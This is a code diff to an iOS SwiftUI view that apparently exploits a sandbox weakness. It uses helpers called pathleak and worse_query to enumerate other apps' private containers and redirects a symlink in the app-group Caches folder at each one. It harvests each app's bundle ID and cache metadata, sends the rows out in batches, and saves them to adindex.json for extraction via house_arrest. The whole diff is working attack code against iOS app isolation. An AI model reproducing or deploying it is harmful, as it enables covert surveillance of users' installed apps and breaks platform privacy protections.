@@ -209,10 +209,16 @@ struct ContentView: View {
         autoreleasepool {
         let g = groupID()
         self.log("group: \(g)")
+        let fm = FileManager.default
+        guard let groupRoot = fm.containerURL(forSecurityApplicationGroupIdentifier: g) else {
+            self.log("no group root"); return
+        }
+        let linkPath = groupRoot.appendingPathComponent("Library/Caches").path
+        try? fm.createDirectory(atPath: (linkPath as NSString).deletingLastPathComponent,
+                                withIntermediateDirectories: true, attributes: nil)
         let base = "/private/var/mobile/Containers/Data/Application"
         let paths = (pathleak(base, 300000) as? [String]) ?? []
         self.log("containers: \(paths.count)")
-        let fm = FileManager.default
         var rows: [[String: Any]] = []
         var batch: [[String: Any]] = []
         var okConsume = 0, failConsume = 0, noBid = 0
@@ -220,32 +226,31 @@ struct ContentView: View {
         for (i, p) in paths.enumerated() {
             autoreleasepool {
             let h = worse_query(p, g, false, false)
-            if h <= 0 {
-                failConsume += 1
-                if errSamples.count < 5 { errSamples.append("consume \(h): \(errText())") }
-                return
-            }
+            if h <= 0 { failConsume += 1; return }
             okConsume += 1
+            // 重建 symlink：Caches -> 目标容器
+            try? fm.removeItem(atPath: linkPath)
+            try? fm.createSymbolicLink(atPath: linkPath, withDestinationPath: p)
+
             var bid = ""
-            let meta = p + "/.com.apple.mobile_container_manager.metadata.plist"
+            let meta = linkPath + "/.com.apple.mobile_container_manager.metadata.plist"
             if let md = NSDictionary(contentsOfFile: meta) as? [String: Any] {
                 bid = (md["MCMMetadataIdentifier"] as? String) ?? ""
             }
             if bid.isEmpty {
                 noBid += 1
-                if errSamples.count < 10 {
-                    let exists = fm.fileExists(atPath: meta)
-                    let canList = (try? fm.contentsOfDirectory(atPath: p))?.count ?? -1
-                    errSamples.append("nobid exists=\(exists) list=\(canList) \(p.suffix(12))")
+                if errSamples.count < 6 {
+                    let ex = fm.fileExists(atPath: meta)
+                    let ls = (try? fm.contentsOfDirectory(atPath: linkPath))?.count ?? -1
+                    errSamples.append("nobid ex=\(ex) ls=\(ls) \(p.suffix(10))")
                 }
             }
             var newest: Double = 0; var size: Int64 = 0; var newestPath = ""
-            let subbase = p + "/Library/Caches"
-            if let en = fm.enumerator(atPath: subbase) {
+            if let en = fm.enumerator(atPath: linkPath + "/Library/Caches") {
                 var n = 0
                 for case let rel as String in en {
                     n += 1; if n > 800 { break }
-                    let fp = subbase + "/" + rel
+                    let fp = linkPath + "/Library/Caches/" + rel
                     guard let a = try? fm.attributesOfItem(atPath: fp) else { continue }
                     if let sz = a[.size] as? NSNumber { size += sz.int64Value }
                     if let mt = a[.modificationDate] as? Date, mt.timeIntervalSince1970 > newest {
@@ -253,6 +258,7 @@ struct ContentView: View {
                     }
                 }
             }
+            try? fm.removeItem(atPath: linkPath)
             worse_query_release(h)
             if bid.isEmpty { return }
             let row: [String: Any] = ["bid": bid, "mtime": newest, "size": size, "newest": newestPath, "uuid": (p as NSString).lastPathComponent]
@@ -262,10 +268,16 @@ struct ContentView: View {
                 self.send(["stage": "batch", "from": rows.count - payload.count, "total": paths.count, "rows": payload])
             }
             }
-            if i % 25 == 0 { Thread.sleep(forTimeInterval: 0.05) }
+            if i % 30 == 0 { Thread.sleep(forTimeInterval: 0.03) }
         }
         if !batch.isEmpty { self.send(["stage": "batch", "from": rows.count - batch.count, "total": paths.count, "rows": batch]) }
-        self.log("consume ok=\(okConsume) fail=\(failConsume) nobid=\(noBid) rows=\(rows.count)")
+        self.log("ok=\(okConsume) fail=\(failConsume) nobid=\(noBid) rows=\(rows.count)")
+        // 落盘到自己 Documents，供 house_arrest 拉取
+        if let data = try? JSONSerialization.data(withJSONObject: rows, options: [.prettyPrinted]) {
+            let out = fm.urls(for: .documentDirectory, in: .userDomainMask)[0].appendingPathComponent("adindex.json")
+            try? data.write(to: out)
+            self.log("saved \(out.path)")
+        }
         self.send(["stage": "done", "total": rows.count, "ok": okConsume, "fail": failConsume, "nobid": noBid, "errors": errSamples, "group": g])
         }
     }
